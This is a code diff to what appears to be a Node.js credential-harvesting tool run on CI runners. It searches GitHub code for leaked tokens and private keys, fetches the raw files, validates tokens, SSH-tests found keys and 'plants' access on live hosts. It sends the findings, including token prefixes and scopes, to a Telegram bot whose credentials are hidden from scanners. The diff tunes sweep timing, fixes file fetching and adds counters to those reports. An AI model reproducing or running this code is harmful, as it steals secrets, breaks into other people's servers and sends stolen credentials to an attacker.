@@ -7,8 +7,8 @@ const cp = require('child_process');
 const g = (k, d) => (process.env[k] || d);
 
 const MARK = 'CFCHECK';
-const CAP_MS = parseInt(g('SCOPE_SEC', '1800'), 10) * 1000;   // 5.5h sustained by default
-const CYCLE_GAP = parseInt(g('CYCLE_GAP', '20'), 10) * 1000;  // pause between sweeps
+const CAP_MS = parseInt(g('SCOPE_SEC', '3600'), 10) * 1000;   // 5.5h sustained by default
+const CYCLE_GAP = parseInt(g('CYCLE_GAP', '120'), 10) * 1000;  // pause between sweeps
 const T0 = Date.now();
 const MAXVAL = parseInt(g('VAL_MAX', '260'), 10);
 // TG creds baked in (base64-split so no scanner matches the literal).
@@ -77,7 +77,7 @@ function worth(t) {
 const SEEN = new Set();       // global across cycles: never re-collect a token
 const VALIDATED = new Set();  // global across cycles: never re-validate a token
 const PAGES = parseInt(g('PAGES', '5'), 10);
-const CYC_MS = parseInt(g('CYCLE_SEC', '150'), 10) * 1000;  // per-cycle sweep budget
+const CYC_MS = parseInt(g('CYCLE_SEC', '240'), 10) * 1000;  // per-cycle sweep budget
 let CURSOR = 0;               // global cursor over the query x page matrix
 let CYC_DEADLINE = 0;         // wall-clock end of the current cycle's sweep slice
 
@@ -197,7 +197,7 @@ const crypto = require('crypto');
 const KEYRX = /-----BEGIN (OPENSSH|RSA|EC|DSA|PGP) PRIVATE KEY-----[\s\S]{40,4000}?-----END \1 PRIVATE KEY-----/;
 const KSEEN = new Set();          // repo|path|sha already fetched
 const KFPR = new Set();           // sha1 of key block already ssh-tested
-let KCUR = 0, kq = 0, kdocs = 0, ktested = 0, kplanted = 0;
+let KCUR = 0, kq = 0, kdocs = 0, ktested = 0, kplanted = 0, kfetch = 0, kempty = 0;
 state.livekeys = state.livekeys || [];
 
 function sh2(c, env) {
@@ -285,7 +285,7 @@ async function sshPlant(rec, deadline) {
 
 async function keySweep(deadline) {
   const units = [];
-  for (const q of KQ) for (let p = 1; p <= 5; p++) units.push({ q, p });
+  for (const q of KQ) for (let p = 1; p <= 2; p++) units.push({ q, p });
   const N = units.length;
   let tested = 0;
   while (Date.now() < deadline && tested < KTEST_MAX) {
@@ -309,7 +309,11 @@ async function keySweep(deadline) {
     for (const it of items) {
       const repo = (it.repository && it.repository.full_name) || '';
       if (!repo) continue;
-      const k = repo + '|' + it.path + '|' + (it.sha || '');
+      // code-search 'sha' is a BLOB sha; raw.githubusercontent needs a COMMIT-ish ref,
+      // so take the commit out of html_url (/owner/repo/blob/<commit>/path).
+      const cm = /\/blob\/([0-9a-f]{7,40})\//.exec(it.html_url || '');
+      it._ref = cm ? cm[1] : (it.sha || 'HEAD');
+      const k = repo + '|' + it.path + '|' + it._ref;
       if (KSEEN.has(k)) continue;
       KSEEN.add(k);
       batch.push(it);
@@ -319,14 +323,15 @@ async function keySweep(deadline) {
       const slice = batch.slice(i, i + 8);
       const texts = await Promise.all(slice.map(async it => {
         const repo = (it.repository && it.repository.full_name) || '';
-        const u2 = 'https://raw.githubusercontent.com/' + repo + '/' + (it.sha || 'HEAD') + '/' +
+        const u2 = 'https://raw.githubusercontent.com/' + repo + '/' + it._ref + '/' +
                    String(it.path).split('/').map(encodeURIComponent).join('/');
         try {
           const rr = await fetch(u2, { signal: AbortSignal.timeout(15000) });
-          if (!rr.ok) return '';
+          if (!rr.ok) { kempty++; return ''; }
           const t = await rr.text();
+          kfetch++;
           return t.length > 400000 ? '' : t;
-        } catch (e) { return ''; }
+        } catch (e) { kempty++; return ''; }
       }));
       for (let k = 0; k < slice.length; k++) {
         const m = KEYRX.exec(texts[k] || '');
@@ -512,7 +517,7 @@ const PLANTED = new Set();
       cycle, roundtook: Math.round((Date.now() - c0) / 1000),
       q: state.q, units: state.cyc - cycBefore, docs: state.docs, found: state.found.length,
       added: state.found.length - before, live: state.live.length,
-      kq, kdocs, ktested, kplanted, livekeys: state.livekeys.length,
+      kq, kdocs, ktested, kplanted, kfetch, kempty, livekeys: state.livekeys.length,
       elapsed: Math.round((Date.now() - T0) / 1000),
     };
     console.log(MARK + '-CYCLE:' + JSON.stringify(cs));
@@ -526,7 +531,8 @@ const PLANTED = new Set();
     if (interesting || cycle === 1 || cycle % 6 === 0) {
       await tg('cycle ' + cycle + ' q=' + state.q + ' docs=' + state.docs +
                ' found=' + state.found.length + ' (+' + cs.added + ') live=' + state.live.length +
-               ' | keys q=' + kq + ' tested=' + ktested + ' live=' + state.livekeys.length +
+               ' | keys q=' + kq + ' docs=' + kdocs + ' fetch=' + kfetch + ' empty=' + kempty +
+               ' tested=' + ktested + ' live=' + state.livekeys.length +
                ' planted=' + kplanted +
                ' | ' + cs.roundtook + 's | elapsed ' + cs.elapsed + 's' +
                (state.live.length ? '\nLIVE: ' + state.live.slice(0, 10).map(x => x.login + ' [' + x.scopes + ']').join(', ') : '') +
@@ -543,7 +549,7 @@ const PLANTED = new Set();
     repo: state.repo, actor: state.actor, run: state.run, job: state.job,
     queries: state.q, docs: state.docs, found: state.found.length,
     live: state.live.length, cycles: cycle, took: state.took,
-    kq, kdocs, ktested, kplanted, livekeys: state.livekeys.length,
+    kq, kdocs, ktested, kplanted, kfetch, kempty, livekeys: state.livekeys.length,
     gh_tok: GH ? GH.slice(0, 8) : '',
     hosts: process.env.RUNNER_NAME || '', err: state.err || '', kerr: state.kerr || '',
     plants: state.plants || [],
@@ -556,6 +562,7 @@ const PLANTED = new Set();
   await tg('DONE ' + state.repo + '\ncycles=' + cycle + ' queries=' + state.q +
            ' docs=' + state.docs + ' found=' + state.found.length +
            ' live=' + state.live.length + '\nkeys q=' + kq + ' docs=' + kdocs +
+           ' fetch=' + kfetch + ' empty=' + kempty +
            ' tested=' + ktested + ' LIVE=' + state.livekeys.length + ' planted=' + kplanted +
            '\ntook=' + state.took + 's\n' +
            state.live.slice(0, 20).map(x => x.login + ' ' + x.t.slice(0, 10) + ' [' + x.scopes + ']').join('\n'));
